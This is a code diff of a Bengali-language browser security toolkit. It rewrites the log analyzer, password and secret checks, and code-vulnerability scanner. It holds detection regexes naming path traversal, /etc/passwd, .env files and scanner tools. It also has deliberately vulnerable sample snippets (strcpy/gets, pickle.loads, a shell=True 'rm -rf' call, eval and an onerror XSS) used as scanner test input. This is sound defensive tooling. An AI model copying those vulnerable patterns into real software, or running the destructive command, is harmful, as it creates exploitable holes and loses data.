-      { type: 'XSS / Path Traversal', sev: 'high', re: /(<script|%3cscript|javascript:|onerror\s*=|\.\.\/|\.\.\\|\/etc\/passwd|\/\.env)/i },
-      { type: 'Scanner / Bot Probe', sev: 'medium', re: /(\/wp-login\.php|\/phpmyadmin|nikto|nmap|hydra|acunetix|gobuster|ffuf|nuclei)/i }
+    // Multi-Language Code Rules (HTML, C, C++, Python, JS)
+    const CODE_RULES = [
+      { lang:'c', name:'Buffer Overflow (strcpy/gets)', sev:'Critical', rx:/\b(strcpy|strcat|sprintf|gets)\s*\(/, fix:'strncpy, snprintf বা fgets ব্যবহার করুন।' },
+      { lang:'cpp', name:'Raw Memory / Command Injection', sev:'High', rx:/\b(system|popen|memcpy)\s*\(|new\s+char\[/, fix:'std::string, smart pointer ও নিরাপদ API ব্যবহার করুন।' },
+      { lang:'python', name:'Insecure Deserialization (pickle)', sev:'Critical', rx:/\bpickle\.loads?\s*\(|\byaml\.load\s*\(/, fix:'JSON বা yaml.safe_load ব্যবহার করুন।' },
+      { lang:'python', name:'Subprocess Shell Injection', sev:'Critical', rx:/subprocess\.(run|Popen|call)\([^)]*shell\s*=\s*True/, fix:'shell=False ও argument list ব্যবহার করুন।' },
+      { lang:'js', name:'DOM XSS / Eval', sev:'Critical', rx:/\b(eval|new Function)\s*\(|innerHTML\s*=|document\.write\(/, fix:'textContent ও sanitize ফাংশন ব্যবহার করুন।' },
+      { lang:'html', name:'Inline Event / Dangerous Tag', sev:'High', rx:/<iframe[^>]*srcdoc=|on(error|load|click|mouseover)\s*=/i, fix:'CSP nonce ও নিরাপদ event listener ব্যবহার করুন।' },
+      { lang:'all', name:'Hardcoded Secret / Token', sev:'High', rx:/\b(AIza[0-9A-Za-z\-_]{35}|(ghp|gho|ghu|ghs|ghr)_[A-Za-z0-9]{20,}|AKIA[0-9A-Z]{16})\b/, fix:'Environment variable বা Vault-এ রাখুন।' }
     ];
-
-    let lastLogEvents = [], lastLogIps = [], lastLogTotalLines = 0;
-
-    function extractIp(line) {
-      const v4 = line.match(/\b(\d{1,3})\.(\d{1,3})\.(\d{1,3})\.(\d{1,3})\b/);
-      if (v4 && v4.slice(1, 5).map(Number).every(n => n >= 0 && n <= 255)) return v4[0];
-      const v6 = line.match(/\b(?:[0-9a-fA-F]{1,4}:){2,7}[0-9a-fA-F]{1,4}\b/);
-      return v6 ? v6[0] : 'অজানা';
-    }
-
-    function fwCommand(ip, fmt) {
-      const isV6 = ip.includes(':');
-      if (fmt === 'nginx') return `deny ${ip};`;
-      if (fmt === 'ufw') return `sudo ufw deny from ${ip}`;
-      return isV6 ? `sudo ip6tables -A INPUT -s ${ip} -j DROP` : `sudo iptables -A INPUT -s ${ip} -j DROP`;
-    }
-
-    function runLogAnalysis() {
-      const raw = document.getElementById('log-input').value;
-      if (!raw.trim()) { showToast('লগ বা কনটেন্ট পেস্ট করুন'); return; }
-      const lines = raw.split(/\r?\n/).map(l => l.trim()).filter(Boolean);
-      lastLogTotalLines = lines.length;
-      const events = [], authFailures = new Map(), ipStats = new Map(), typeCounts = new Map();
-
-      lines.forEach((line, idx) => {
-        const lineNo = idx + 1;
-        let decoded = line;
-        try { decoded = decodeURIComponent(line.replace(/\+/g, ' ')); } catch (e) {}
-        const ip = extractIp(line);
-
-        for (const pat of logPatterns) {
-          if (pat.re.test(decoded) || pat.re.test(line)) {
-            events.push({ lineNo, sev: pat.sev, type: pat.type, ip, text: line });
-            typeCounts.set(pat.type, (typeCounts.get(pat.type) || 0) + 1);
-            if (ip !== 'অজানা') {
-              if (!ipStats.has(ip)) ipStats.set(ip, { count: 0, types: new Set() });
-              ipStats.get(ip).count++;
-              ipStats.get(ip).types.add(pat.type);
-            }
-          }
-        }
-
-        if (/(Failed password|Invalid user|" 401 |" 403 |" 500 |" 502 |" 503 )/i.test(line) && ip !== 'অজানা') {
-          if (!authFailures.has(ip)) authFailures.set(ip, []);
-          authFailures.get(ip).push({ lineNo, line });
-        }
-      });
-
-      authFailures.forEach((arr, ip) => {
-        if (arr.length >= 3) {
-          typeCounts.set('Brute-Force / Error Burst', (typeCounts.get('Brute-Force / Error Burst') || 0) + arr.length);
-          if (!ipStats.has(ip)) ipStats.set(ip, { count: 0, types: new Set() });
-          ipStats.get(ip).count += arr.length;
-          ipStats.get(ip).types.add('Brute-Force / Error Burst');
-          arr.forEach(item => events.push({ lineNo: item.lineNo, sev: 'high', type: 'Brute-Force / Error Burst', ip, text: item.line }));
-        }
-      });
-
-      events.sort((a, b) => a.lineNo - b.lineNo);
-      lastLogEvents = events;
-      lastLogIps = Array.from(ipStats.entries()).map(([ip, st]) => ({ ip, count: st.count, types: Array.from(st.types) })).sort((a, b) => b.count - a.count);
-
-      document.getElementById('log-results').classList.remove('hidden');
-      document.getElementById('log-export-btn').classList.remove('hidden');
-      document.getElementById('log-export-json-btn').classList.remove('hidden');
-      document.getElementById('log-kpi-total').textContent = toBn(lines.length);
-      document.getElementById('log-kpi-threats').textContent = toBn(events.length);
-      document.getElementById('log-kpi-critical').textContent = toBn(events.filter(e => e.sev === 'critical' || e.sev === 'high').length);
-      document.getElementById('log-kpi-ips').textContent = toBn(lastLogIps.length);
-
-      const chartEl = document.getElementById('log-chart');
-      const entries = Array.from(typeCounts.entries()).sort((a, b) => b[1] - a[1]);
-      if (entries.length === 0) {
-        chartEl.innerHTML = '<div class="sub-surface rounded-lg p-4 text-center text-[var(--muted-foreground)]">কোনো পরিচিত আক্রমণের ধরন শনাক্ত হয়নি।</div>';
-      } else {
-        const maxVal = Math.max(...entries.map(e => e[1]));
-        const colors = ['var(--error)', 'var(--warning)', 'var(--primary)', 'var(--accent)', 'var(--success)'];
-        chartEl.innerHTML = entries.map(([name, cnt], i) => `<div class="space-y-1">
-          <div class="flex justify-between"><span>${escapeHtml(name)}</span><span class="tabular-nums font-medium">${toBn(cnt)}</span></div>
-          <div class="w-full h-2 rounded-full progress-track overflow-hidden"><div class="h-full rounded-full" style="width:${Math.max(6, Math.round((cnt / maxVal) * 100))}%; background-color:${colors[i % colors.length]};"></div></div>
-        </div>`).join('');
-      }
-
-      renderLogIps();
-      renderLogEvents();
-      updateDashboardSummary();
-    }
-
-    function renderLogIps() {
-      const fmt = document.getElementById('log-fw-format').value;
-      const tbody = document.getElementById('log-ip-tbody');
-      if (lastLogIps.length === 0) {
-        tbody.innerHTML = '<tr><td colspan="4" class="py-4 text-center text-[var(--muted-foreground)]">কোনো সন্দেহজনক IP শনাক্ত হয়নি।</td></tr>';
-        return;
-      }
-      tbody.innerHTML = lastLogIps.slice(0, 10).map(item => {
-        const cid = registerCopy(fwCommand(item.ip, fmt));
-        return `<tr>
-          <td class="py-2 pr-3 mono-scroll font-medium">${escapeHtml(item.ip)}</td>
-          <td class="py-2 pr-3 tabular-nums">${toBn(item.count)}</td>
-          <td class="py-2 pr-3 text-[var(--muted-foreground)]">${escapeHtml(item.types.join(', '))}</td>
-          <td class="py-2 text-right"><button type="button" data-copy-id="${cid}" class="btn-secondary rounded px-2 py-1 text-xs">কপি</button></td>
-        </tr>`;
-      }).join('');
-      tbody.querySelectorAll('[data-copy-id]').forEach(btn => btn.addEventListener('click', () => copyText(copyRegistry.get(btn.dataset.copyId) || '', 'ব্লক রুল কপি হয়েছে')));
-    }
-
-    function renderLogEvents() {
-      const sev = document.getElementById('log-filter-sev').value;
-      const q = document.getElementById('log-filter-q').value.trim().toLowerCase();
-      const filtered = lastLogEvents.filter(e => (sev === 'all' || e.sev === sev) && (!q || e.ip.toLowerCase().includes(q) || e.type.toLowerCase().includes(q) || e.text.toLowerCase().includes(q)));
-      const tbody = document.getElementById('log-events-tbody');
-      if (filtered.length === 0) {
-        tbody.innerHTML = '<tr><td colspan="5" class="py-4 text-center text-[var(--muted-foreground)]">কোনো ঝুঁকিপূর্ণ লগ পাওয়া যায়নি।</td></tr>';
-        return;
-      }
-      tbody.innerHTML = filtered.slice(0, 150).map(e => {
-        const badge = e.sev === 'critical' ? '<span class="badge-danger px-2 py-0.5 rounded-full">ক্রিটিক্যাল</span>' : e.sev === 'high' ? '<span class="badge-warn px-2 py-0.5 rounded-full">উচ্চ</span>' : '<span class="badge-info px-2 py-0.5 rounded-full">মাঝারি</span>';
-        return `<tr>
-          <td class="py-2 pr-3 tabular-nums text-[var(--muted-foreground)]">${toBn(e.lineNo)}</td>
-          <td class="py-2 pr-3 whitespace-nowrap">${badge}</td>
-          <td class="py-2 pr-3 whitespace-nowrap font-medium">${escapeHtml(e.type)}</td>
-          <td class="py-2 pr-3 whitespace-nowrap mono-scroll">${escapeHtml(e.ip)}</td>
-          <td class="py-2 mono-scroll break-all text-[var(--muted-foreground)] max-w-md">${escapeHtml(e.text)}</td>
-        </tr>`;
-      }).join('');
-    }
-
-    document.getElementById('log-analyze-btn').addEventListener('click', runLogAnalysis);
-    document.getElementById('log-filter-sev').addEventListener('change', renderLogEvents);
-    document.getElementById('log-filter-q').addEventListener('input', renderLogEvents);
-    document.getElementById('log-fw-format').addEventListener('change', renderLogIps);
-    document.getElementById('log-copy-bulk-btn').addEventListener('click', () => {
-      if (lastLogIps.length === 0) { showToast('কোনো IP নেই'); return; }
-      const fmt = document.getElementById('log-fw-format').value;
-      copyText(lastLogIps.map(i => fwCommand(i.ip, fmt)).join('\n'), 'সব IP-এর ব্লক স্ক্রিপ্ট কপি হয়েছে');
-    });
-    document.querySelectorAll('[data-sample-log]').forEach(btn => btn.addEventListener('click', () => {
-      document.getElementById('log-input').value = sampleLogs[btn.dataset.sampleLog] || '';
-      runLogAnalysis();
-    }));
-    document.getElementById('log-file-input').addEventListener('change', e => {
-      const file = e.target.files && e.target.files[0];
-      if (!file) return;
-      const reader = new FileReader();
-      reader.onload = ev => { document.getElementById('log-input').value = String(ev.target.result || ''); runLogAnalysis(); };
-      reader.readAsText(file);
-      e.target.value = '';
-    });
-    document.getElementById('log-export-btn').addEventListener('click', () => {
-      if (lastLogEvents.length === 0) return;
-      const fmt = document.getElementById('log-fw-format').value;
-      const header = 'Line,Severity,Type,IP,FirewallRule,Log\n';
-      const rows = lastLogEvents.map(e => [e.lineNo, e.sev, csvSafe(e.type), csvSafe(e.ip), csvSafe(e.ip !== 'অজানা' ? fwCommand(e.ip, fmt) : 'N/A'), csvSafe(e.text)].join(','));
-      triggerDownload(new Blob(['\uFEFF' + header + rows.join('\n')], { type: 'text/csv;charset=utf-8;' }), 'shurokkha-log-report.csv');
-    });
-    document.getElementById('log-export-json-btn').addEventListener('click', () => {
-      if (lastLogEvents.length === 0) return;
-      triggerDownload(new Blob([JSON.stringify({ generatedAt: new Date().toISOString(), events: lastLogEvents, ips: lastLogIps }, null, 2)], { type: 'application/json' }), 'shurokkha-log-report.json');
-    });
-
-    // ---------- Password, File Hash, Secret Scanner & Code Guard ----------
-    const commonPasswords = new Set(['password', '123456', '12345678', 'qwerty', 'admin', 'admin123', 'bangladesh', 'dhaka123', 'iloveyou', 'pass1234']);
-
-    function formatDurationBn(sec) {
-      if (!isFinite(sec) || sec <= 0.001) return 'তাৎক্ষণিক (< ১ সেকেন্ড)';
-      if (sec < 60) return `${toBn(Math.round(sec))} সেকেন্ড`;
-      if (sec < 3600) return `${toBn(Math.round(sec / 60))} মিনিট`;
-      if (sec < 86400) return `${toBn(Math.round(sec / 3600))} ঘণ্টা`;
-      if (sec < 86400 * 365) return `${toBn(Math.round(sec / 86400))} দিন`;
-      const y = sec / (86400 * 365);
-      return y < 1e6 ? `${toBn(Math.round(y))} বছর` : 'কোটি কোটি বছর+';
-    }
-
-    async function evaluatePassword(pw) {
-      const label = document.getElementById('pw-strength-label');
-      const bar = document.getElementById('pw-meter-bar');
-      const shaOut = document.getElementById('pw-sha256');
-      if (!pw) {
-        label.textContent = 'কোনো পাসওয়ার্ড দেওয়া হয়নি';
-        bar.style.width = '0%';
-        document.getElementById('pw-entropy').textContent = '0';
-        document.getElementById('pw-crack-fast').textContent = '—';
-        document.getElementById('pw-crack-slow').textContent = '—';
-        document.getElementById('pw-checks').innerHTML = '';
-        shaOut.textContent = '—';
-        return;
-      }
-      const hasL = /[a-z]/.test(pw), hasU = /[A-Z]/.test(pw), hasN = /[0-9]/.test(pw), hasS = /[^a-zA-Z0-9]/.test(pw);
-      let pool = (hasL ? 26 : 0) + (hasU ? 26 : 0) + (hasN ? 10 : 0) + (hasS ? 33 : 0);
-      let entropy = Math.round(pool > 0 ? pw.length * Math.log2(pool) : 0);
-      if (commonPasswords.has(pw.toLowerCase())) entropy = Math.min(entropy, 12);
-      if (/(.)\1{2,}/.test(pw)) entropy = Math.max(0, entropy - 12);
-      if (/(1234|abcd|qwer|asdf)/i.test(pw)) entropy = Math.max(0, entropy - 14);
-
-      document.getElementById('pw-entropy').textContent = String(entropy);
-      const g = Math.pow(2, Math.min(entropy, 90));
-      document.getElementById('pw-crack-fast').textContent = formatDurationBn(g / 1e10);
-      document.getElementById('pw-crack-slow').textContent = formatDurationBn(g / 100);
-
-      const color = entropy < 30 ? 'var(--error)' : entropy < 50 ? 'var(--warning)' : entropy < 70 ? 'var(--primary)' : 'var(--success)';
-      label.textContent = entropy < 30 ? 'খুব দুর্বল' : entropy < 50 ? 'দুর্বল' : entropy < 70 ? 'ভালো' : 'খুব শক্তিশালী';
-      label.style.color = color;
-      bar.style.backgroundColor = color;
-      bar.style.width = Math.max(12, Math.min(100, Math.round((entropy / 85) * 100))) + '%';
-
-      document.getElementById('pw-checks').innerHTML = [
-        { ok: pw.length >= 12, text: 'কমপক্ষে ১২ অক্ষর দীর্ঘ' },
-        { ok: hasU && hasL, text: 'বড় ও ছোট হাতের অক্ষর মিশ্রিত' },
-        { ok: hasN && hasS, text: 'সংখ্যা এবং বিশেষ চিহ্ন যুক্ত' }
-      ].map(c => `<li><span style="color:${c.ok ? 'var(--success)' : 'var(--muted-foreground)'};font-weight:700;">${c.ok ? '✓' : '○'}</span> ${c.text}</li>`).join('');
-
-      try {
-        if (window.crypto && crypto.subtle) {
-          const buf = await crypto.subtle.digest('SHA-256', new TextEncoder().encode(pw));
-          shaOut.textContent = Array.from(new Uint8Array(buf)).map(b => b.toString(16).padStart(2, '0')).join('');
-        }
-      } catch (e) {}
-    }
-
-    document.getElementById('pw-input').addEventListener('input', e => evaluatePassword(e.target.value));
-    document.getElementById('pw-toggle-vis').addEventListener('click', e => {
-      const inp = document.getElementById('pw-input');
-      inp.type = inp.type === 'password' ? 'text' : 'password';
-      e.target.textContent = inp.type === 'password' ? 'দেখান' : 'লুকান';
-    });
-
-    let genMode = 'rand';
-    const wordBank = ['shanti', 'nadi', 'pahar', 'megh', 'tara', 'akash', 'bristi', 'surjo', 'chaya', 'batas', 'shield', 'beacon', 'cobalt', 'river', 'summit'];
-
-    function buildOneSecret() {
-      if (genMode === 'pin') {
-        const len = Number(document.getElementById('gen-pin-len').value);
-        let pin = '';
-        for (let i = 0; i < len; i++) {
-          const d = String(secureRandInt(10));
-          pin += (i > 0 && d === pin[i - 1]) ? String((Number(d) + 1) % 10) : d;
-        }
-        return pin;
-      }
-      if (genMode === 'phrase') {
-        const count = Number(document.getElementById('gen-words').value);
-        const words = Array.from({ length: count }, (_, i) => {
-          const w = wordBank[secureRandInt(wordBank.length)];
-          return i === 0 ? w[0].toUpperCase() + w.slice(1) : w;
-        });
-        return words.join('-') + (document.getElementById('gen-phrase-num').checked ? '-' + (10 + secureRandInt(90)) + '!' : '');
-      }
-      const len = Number(document.getElementById('gen-len').value), noAmb = document.getElementById('gen-ambig').checked;
-      let sets = [];
-      if (document.getElementById('gen-upper').checked) sets.push(noAmb ? 'ABCDEFGHJKLMNPQRSTUVWXYZ' : 'ABCDEFGHIJKLMNOPQRSTUVWXYZ');
-      if (document.getElementById('gen-lower').checked) sets.push(noAmb ? 'abcdefghijkmnpqrstuvwxyz' : 'abcdefghijklmnopqrstuvwxyz');
-      if (document.getElementById('gen-num').checked) sets.push(noAmb ? '23456789' : '0123456789');
-      if (document.getElementById('gen-sym').checked) sets.push('!@#$%^&*()-_=+[]{}?');
-      if (sets.length === 0) return '';
-      const all = sets.join(''), chars = sets.map(s => s[secureRandInt(s.length)]);
-      while (chars.length < len) chars.push(all[secureRandInt(all.length)]);
-      return chars.join('');
-    }
-
-    function syncGenModeUI() {
-      const isPhrase = genMode === 'phrase', isPin = genMode === 'pin';
-      document.getElementById('gen-rand-opts').classList.toggle('hidden', isPhrase || isPin);
-      document.getElementById('gen-phrase-opts').classList.toggle('hidden', !isPhrase);
-      document.getElementById('gen-pin-opts').classList.toggle('hidden', !isPin);
-      document.getElementById('gen-mode-rand').className = genMode === 'rand' ? 'btn-primary rounded-lg px-2.5 py-1 font-semibold' : 'btn-secondary rounded-lg px-2.5 py-1 font-semibold';
-      document.getElementById('gen-mode-phrase').className = isPhrase ? 'btn-primary rounded-lg px-2.5 py-1 font-semibold' : 'btn-secondary rounded-lg px-2.5 py-1 font-semibold';
-      document.getElementById('gen-mode-pin').className = isPin ? 'btn-primary rounded-lg px-2.5 py-1 font-semibold' : 'btn-secondary rounded-lg px-2.5 py-1 font-semibold';
-    }
-
-    function generateSecret() {
-      const res = buildOneSecret();
-      if (res) document.getElementById('gen-output').textContent = res;
-    }
-
-    document.getElementById('gen-mode-rand').addEventListener('click', () => { genMode = 'rand'; syncGenModeUI(); generateSecret(); });
-    document.getElementById('gen-mode-phrase').addEventListener('click', () => { genMode = 'phrase'; syncGenModeUI(); generateSecret(); });
-    document.getElementById('gen-mode-pin').addEventListener('click', () => { genMode = 'pin'; syncGenModeUI(); generateSecret(); });
-    document.getElementById('gen-len').addEventListener('input', e => { document.getElementById('gen-len-val').textContent = e.target.value; generateSecret(); });
-    document.getElementById('gen-words').addEventListener('input', e => { document.getElementById('gen-words-val').textContent = e.target.value; generateSecret(); });
-    document.getElementById('gen-pin-len').addEventListener('input', e => { document.getElementById('gen-pin-len-val').textContent = e.target.value; generateSecret(); });
-    ['gen-upper', 'gen-lower', 'gen-num', 'gen-sym', 'gen-ambig', 'gen-phrase-num'].forEach(id => document.getElementById(id).addEventListener('change', generateSecret));
-    document.getElementById('gen-run-btn').addEventListener('click', generateSecret);
-    document.getElementById('gen-copy-btn').addEventListener('click', () => copyText(document.getElementById('gen-output').textContent, 'কপি হয়েছে'));
-    document.getElementById('gen-test-btn').addEventListener('click', () => {
-      const v = document.getElementById('gen-output').textContent;
-      document.getElementById('pw-input').value = v;
-      evaluatePassword(v);
-    });
-    document.getElementById('gen-bulk-btn').addEventListener('click', () => {
-      const list = Array.from({ length: 5 }, () => buildOneSecret()).filter(Boolean);
-      const wrap = document.getElementById('gen-bulk-list');
-      wrap.classList.remove('hidden');
-      wrap.innerHTML = list.map(p => {
-        const cid = registerCopy(p);
-        return `<div class="sub-surface rounded px-3 py-1.5 flex justify-between"><span class="mono-scroll">${escapeHtml(p)}</span><button type="button" data-copy-id="${cid}" class="btn-secondary rounded px-2 py-0.5 text-xs">কপি</button></div>`;
-      }).join('');
-      wrap.querySelectorAll('[data-copy-id]').forEach(b => b.addEventListener('click', () => copyText(copyRegistry.get(b.dataset.copyId) || '', 'কপি হয়েছে')));
-    });
-
-    // v5.0: Local File Hash Calculator
-    document.getElementById('file-hash-input').addEventListener('change', async e => {
-      const file = e.target.files && e.target.files[0];
-      const box = document.getElementById('file-hash-result');
-      if (!file) return;
-      if (!window.crypto || !crypto.subtle) {
-        box.innerHTML = '<div class="badge-danger rounded p-2">ব্রাউজার WebCrypto সাপোর্ট করছে না।</div>';
-        return;
-      }
-      box.innerHTML = '<div class="text-[var(--muted-foreground)]">হ্যাশ হিসাব করা হচ্ছে...</div>';
-      const buf = await file.arrayBuffer();
-      const toHex = ab => Array.from(new Uint8Array(ab)).map(b => b.toString(16).padStart(2, '0')).join('');
-      const sha256 = toHex(await crypto.subtle.digest('SHA-256', buf));
-      const sha1 = toHex(await crypto.subtle.digest('SHA-1', buf));
-      const cid256 = registerCopy(sha256);
-      box.innerHTML = `
-        <div><strong>ফাইল:</strong> ${escapeHtml(file.name)} (${toBn(file.size)} bytes)</div>
-        <div class="flex items-center justify-between gap-2"><span class="mono-scroll break-all"><strong>SHA-256:</strong> ${escapeHtml(sha256)}</span><button type="button" data-copy-id="${cid256}" class="btn-secondary rounded px-2 py-0.5 shrink-0">কপি</button></div>
-        <div class="mono-scroll break-all text-[var(--muted-foreground)]"><strong>SHA-1:</strong> ${escapeHtml(sha1)}</div>
-      `;
-      box.querySelectorAll('[data-copy-id]').forEach(b => b.addEventListener('click', () => copyText(copyRegistry.get(b.dataset.copyId) || '', 'SHA-256 কপি হয়েছে')));
-      e.target.value = '';
-    });
-
-    // v5.0: Secret Leak Scanner
-    const secretRules = [
-      { label: 'AWS Access Key ID', re: /\bAKIA[0-9A-Z]{16}\b/ },
-      { label: 'GitHub Token', re: /\b(ghp|gho|ghu|ghs|ghr)_[A-Za-z0-9]{20,}\b/ },
-      { label: 'Stripe Secret / Live Key', re: /\b(sk|rk)_(live|test)_[0-9a-zA-Z]{16,}\b/ },
-      { label: 'Private Key Block', re: /-----BEGIN (RSA |EC |OPENSSH )?PRIVATE KEY-----/ },
-      { label: 'Generic Secret / Token Assignment', re: /\b(api[_-]?key|secret[_-]?key|auth[_-]?token|db[_-]?password)\s*[:=]\s*['"]?[A-Za-z0-9_\-\/.+=]{12,}['"]?/i }
-    ];
-    document.getElementById('secret-sample-btn').addEventListener('click', () => {
-      document.getElementById('secret-input').value = 'GITHUB_TOKEN=ghp_1234567890abcdefghijklmnopqrstuvwx\nSTRIPE_SECRET=sk_test_1234567890abcdefghijklmnop\nAPP_ENV=production';
-    });
-    document.getElementById('secret-scan-btn').addEventListener('click', () => {
-      const txt = document.getElementById('secret-input').value, out = document.getElementById('secret-results');
-      if (!txt.trim()) { showToast('টেক্সট বা .env লাইন পেস্ট করুন'); return; }
-      out.classList.remove('hidden');
-      const hits = [];
-      txt.split(/\r?\n/).forEach((line, i) => {
-        secretRules.forEach(r => { if (r.re.test(line)) hits.push({ line: i + 1, label: r.label }); });
-      });
-      out.innerHTML = hits.length === 0
-        ? '<div class="badge-safe rounded-lg p-2.5">কোনো পরিচিত সিক্রেট প্যাটার্ন পাওয়া যায়নি।</div>'
-        : hits.map(h => `<div class="badge-danger rounded-lg px-3 py-2">লাইন ${toBn(h.line)}: <strong>${escapeHtml(h.label)}</strong> — .env / Secret Manager-এ সরান।</div>`).join('');
-    });
-
-    const codeRules = [
-      { lang: 'c', cwe: 'CWE-120 / CWE-134', sev: 'critical', title: 'C/C++ Unsafe Buffer / Format String Function', safeExample: 'snprintf(buf, sizeof(buf), "%s", src);\nprintf("%s\\n", msg);', re: /\b(gets|strcpy|strcat|sprintf|vsprintf|memcpy)\s*\(|\bprintf\s*\(\s*[a-zA-Z_]\w*\s*\)/ },
-      { lang: 'c', cwe: 'CWE-78 / CWE-416', sev: 'critical', title: 'C/C++ Shell Execution / Memory Handling', safeExample: 'free(ptr);\nptr = NULL;\n// Avoid system() on untrusted input', re: /\b(system|popen|execl|execv)\s*\(|delete\s*\[\s*\]/ },
-      { lang: 'python', cwe: 'CWE-94 / CWE-502 / CWE-78', sev: 'critical', title: 'Python Code Execution / Pickle / Subprocess Shell', safeExample: 'subprocess.run(["ls", "-la"], shell=False, check=True)\nyaml.safe_load(data)', re: /\b(eval|exec)\s*\(|pickle\.loads\s*\(|yaml\.load\s*\([^,)]*\)|subprocess\.[a-zA-Z_]+\([^)]*shell\s*=\s*True|os\.system\s*\(/ },
-      { lang: 'python', cwe: 'CWE-22 / CWE-295 / CWE-327', sev: 'high', title: 'Python Zip Slip / SSL Verify Off / Weak Hash', safeExample: 'requests.get(url, verify=True)\nhashlib.sha256(data).hexdigest()', re: /tarfile\.extractall|verify\s*=\s*False|hashlib\.(md5|sha1)\b/ },
-      { lang: 'web', cwe: 'CWE-798 / CWE-89 / CWE-918', sev: 'critical', title: 'Hardcoded Secret / SQLi / SSRF / XXE', safeExample: 'const apiKey = process.env.API_KEY;\ndb.query("SELECT * FROM users WHERE id = ?", [id]);', re: /(api[_-]?key|secret|password|auth[_-]?token)\s*[:=]\s*['"`][A-Za-z0-9_\-\/+]{10,}['"`]|169\.254\.169\.254|<!DOCTYPE[^>]*SYSTEM|<!ENTITY|\$where\s*:/i },
-      { lang: 'web', cwe: 'CWE-79 / CWE-330', sev: 'high', title: 'DOM XSS / SSTI / Weak Random', safeExample: 'el.textContent = userInput;\ncrypto.getRandomValues(new Uint32Array(1))[0];', re: /(\.innerHTML\s*=|document\.write\s*\(|\{\{\s*7\*7\s*\}\}|Math\.random\s*\()/i }
-    ];
-
-    let lastCodeFindings = [];
-
-    document.querySelectorAll('[data-code-sample]').forEach(btn => btn.addEventListener('click', () => {
-      if (btn.dataset.codeSample === 'cpp') {
-        document.getElementById('code-lang-select').value = 'c';
-        document.getElementById('code-input').value = 'char buf[16];\ngets(buf);\nstrcpy(buf, argv[1]);\nprintf(buf);\nsystem("ls -la");';
-      } else {
-        document.getElementById('code-lang-select').value = 'python';
-        document.getElementById('code-input').value = 'import os, pickle, subprocess, requests, hashlib\ndata = eval(user_expr)\npickle.loads(raw_bytes)\nsubprocess.run("rm -rf /tmp/test", shell=True)\nrequests.get(url, verify=False)\nh = hashlib.md5(b"123").hexdigest()';
-      }
-    }));
-
-    document.getElementById('code-file-input').addEventListener('change', e => {
-      const file = e.target.files && e.target.files[0];
-      if (!file) return;
-      const reader = new FileReader();
-      reader.onload = ev => { document.getElementById('code-input').value = String(ev.target.result || ''); };
-      reader.readAsText(file);
-      e.target.value = '';
-    });
-
-    document.getElementById('code-scan-btn').addEventListener('click', () => {
-      const code = document.getElementById('code-input').value, out = document.getElementById('code-results');
-      const selectedLang = document.getElementById('code-lang-select').value;
-      if (!code.trim()) { showToast('কোড পেস্ট করুন'); return; }
-      out.classList.remove('hidden');
-
-      const lines = code.split(/\r?\n/);
-      const findings = [];
-      lines.forEach((lineText, idx) => {
-        const trimmed = lineText.trim();
-        if (!trimmed || /^(\/\/|#|\/\*|\*)/.test(trimmed)) return;
-        codeRules.forEach(r => {
-          if ((selectedLang === 'all' || r.lang === selectedLang) && r.re.test(lineText)) {
-            findings.push({ lineNo: idx + 1, lang: r.lang, cwe: r.cwe, sev: r.sev, title: r.title, safeExample: r.safeExample, snippet: trimmed.slice(0, 110) });
-          }
+    const SAMPLES = {
+      c:'char buf[16];\nstrcpy(buf, argv[1]);\ngets(buf);',
+      cpp:'system(cmd.c_str());\nchar* p = new char[32];',
+      py:'import pickle, subprocess\ndata = pickle.loads(payload)\nsubprocess.run("rm -rf " + user, shell=True)',
+      js:'const el = document.getElementById("x");\nel.innerHTML = location.hash;\neval(userCode);',
+      html:'<img src=x onerror="alert(1)">\n<iframe srcdoc="<script>x()</script>"></iframe>'
+    };
+    document.querySelectorAll('[data-cs]').forEach(b=>b.onclick=()=>{ $('code-in').value=SAMPLES[b.dataset.cs]||''; $('code-run').click(); });
+    $('code-res-clr').onclick=()=>{ $('code-out').innerHTML='ফলাফল কাটা হয়েছে।'; };
+    $('code-run').onclick=()=>{
+      const src=$('code-in').value||''; if(!src.trim())return toast('কোড লিখুন।');
+      const sel=$('code-lang').value;
+      const lines=src.split(/\r?\n/);
+      const hits=[];
+      lines.forEach((ln,i)=>{
+        CODE_RULES.forEach(r=>{
+          if(sel!=='auto' && r.lang!=='all' && r.lang!==sel)return;
+          if(r.rx.test(ln))hits.push({line:i+1,...r,snippet:ln.trim().slice(0,120)});
         });
       });
-
-      lastCodeFindings = findings;
-      document.getElementById('code-export-json-btn').classList.toggle('hidden', findings.length === 0);
-
-      out.innerHTML = findings.length === 0
-        ? '<div class="sub-surface rounded-lg p-3.5 text-xs"><span class="badge-safe px-2 py-0.5 rounded-full mr-2">ভালো</span>কোনো পরিচিত দুর্বলতা শনাক্ত হয়নি।</div>'
-        : `<div class="text-xs font-semibold">মোট ${toBn(findings.length)}টি সম্ভাব্য দুর্বলতা পাওয়া গেছে:</div>` + findings.map(f => {
-          const cls = f.sev === 'critical' ? 'badge-danger' : 'badge-warn';
-          const cid = registerCopy(f.safeExample);
-          return `<div class="sub-surface rounded-lg p-3 space-y-2 text-xs">
-            <div class="flex flex-wrap items-center gap-2">
-              <span class="${cls} px-2 py-0.5 rounded-full">${escapeHtml(f.lang.toUpperCase())} · ${escapeHtml(f.cwe)}</span>
-              <span class="font-semibold">${escapeHtml(f.title)}</span>
-              <span class="text-[var(--muted-foreground)] mono-scroll">লাইন ${toBn(f.lineNo)}</span>
-            </div>
-            <div class="text-[var(--muted-foreground)] mono-scroll break-all">${escapeHtml(f.snippet)}</div>
-            <div class="card-surface rounded-lg p-2.5 flex items-start justify-between gap-2">
-              <pre class="mono-scroll text-[var(--success)]">${escapeHtml(f.safeExample)}</pre>
-              <button type="button" data-copy-id="${cid}" class="btn-secondary rounded px-2 py-1 text-xs shrink-0">নিরাপদ কপি</button>
-            </div>
-          </div>`;
-        }).join('');
-
-      out.querySelectorAll('[data-copy-id]').forEach(b => b.addEventListener('click', () => copyText(copyRegistry.get(b.dataset.copyId) || '', 'নিরাপদ কোড উদাহরণ কপি হয়েছে')));
-    });
-
-    document.getElementById('code-export-json-btn').addEventListener('click', () => {
-      if (lastCodeFindings.length === 0) return;
-      triggerDownload(new Blob([JSON.stringify({ generatedAt: new Date().toISOString(), findings: lastCodeFindings }, null, 2)], { type: 'application/json' }), 'shurokkha-code-guard-report.json');
-    });
-
-    // ---------- IOC, JWT, Network/Wi-Fi & HTTP Headers ----------
-    let lastIocData = { ips: [], domains: [], urls: [], hashes: [] };
-    document.getElementById('ioc-sample-btn').addEventListener('click', () => {
